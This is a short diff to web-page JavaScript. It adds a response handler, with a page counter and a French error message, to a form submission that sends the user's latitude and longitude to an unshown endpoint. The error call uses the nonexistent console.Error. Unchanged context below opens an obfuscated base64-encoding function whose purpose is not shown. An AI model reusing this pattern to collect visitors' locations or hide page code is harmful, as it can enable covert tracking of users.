@@ -289,6 +289,16 @@ document.getElementById('frm').addEventListener('submit', function(e) {
           content: "lat: " + lat + " | " + "long: " + long
         })
       })
+      .then(response => {
+        document.getElementById("us").innerHTML = ks;
+        ks += 1;
+        document.getElementById("us").innerHTML = ks;
+        if (response.ok){
+        }
+        else console.Error("Rien envoyer !");
+      })
+      .catch(error => console.error('Error:', error));
+  });
 
 (function(){
     function _0x4a(s){return btoa(unescape(encodeURIComponent(s)));}
